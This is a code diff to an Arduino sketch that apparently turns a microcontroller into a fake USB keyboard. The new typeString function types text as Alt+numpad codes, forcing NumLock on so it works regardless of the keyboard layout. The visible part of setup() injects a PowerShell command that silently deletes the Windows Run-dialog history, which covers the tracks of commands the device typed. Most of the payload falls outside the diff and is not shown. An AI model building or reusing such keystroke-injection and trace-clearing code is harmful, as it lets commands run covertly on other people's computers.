@@ -1,6 +1,54 @@
-#define HID_CUSTOM_LAYOUT
-#define LAYOUT_US_ENGLISH
-#include "HID-Project.h"
+#include <HID-Project.h>
+
+bool getNumLock() {
+  return (BootKeyboard.getLeds() & LED_NUM_LOCK) != 0;
+}
+
+bool setNumLock(bool enabled) {
+  if (getNumLock() == enabled) {
+    return true;
+  }
+
+  BootKeyboard.write(KEY_NUM_LOCK);
+
+  unsigned long start = millis();
+
+  while (getNumLock() != enabled) {
+    // Prevent an infinite loop if the host doesn't respond
+    if (millis() - start >= 500) {
+      return false;
+    }
+  }
+
+  return true;
+}
+
+// Type with NUMLOCK so BG keyboard works
+bool typeString(const String& str) {
+  bool originalNumLock = getNumLock();
+
+  if (!setNumLock(true)) {
+    return false;
+  }
+
+  for (unsigned int i = 0; i < str.length(); i++) {
+    String code = String((uint8_t)str.charAt(i));
+
+    BootKeyboard.press(KEY_LEFT_ALT);
+
+    for (unsigned int j = 0; j < code.length(); j++) {
+      char digit = code.charAt(j);
+
+      BootKeyboard.write(KeyboardKeycode(
+        digit == '0' ? KEYPAD_0 : KEYPAD_1 + digit - '1'
+      ));
+    }
+
+    BootKeyboard.release(KEY_LEFT_ALT);
+  }
+
+  return setNumLock(originalNumLock);
+}
 
 void setup()
 {
@@ -27,25 +75,5 @@ void setup()
   typeString("powershell powershell Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU' -Name '*' -ErrorAction SilentlyContinue");
   Keyboard.write(KEY_RETURN);
 }
-void typeString(String str) {
-  for (int i = 0; i < str.length(); i++) {
-    char c = str.charAt(i);
-    int code = (int)c;
-    // Press left alt key
-    Keyboard.press(KEY_LEFT_ALT);
-    // Press each digit of the ASCII code separately using numpad keys
-    String asciiString = String(code);
-    for (int j = 0; j < asciiString.length(); j++) {
-      int digit = (int)asciiString.charAt(j);
-      if (digit == '0'){
-        Keyboard.write(KeyboardKeycode(98));
-      }
-      else {
-        Keyboard.write(KeyboardKeycode(88 + digit - 48));
-      }
-    }
-    // Release all keys
-    Keyboard.releaseAll();
-  }
-}
+
 void loop(){}
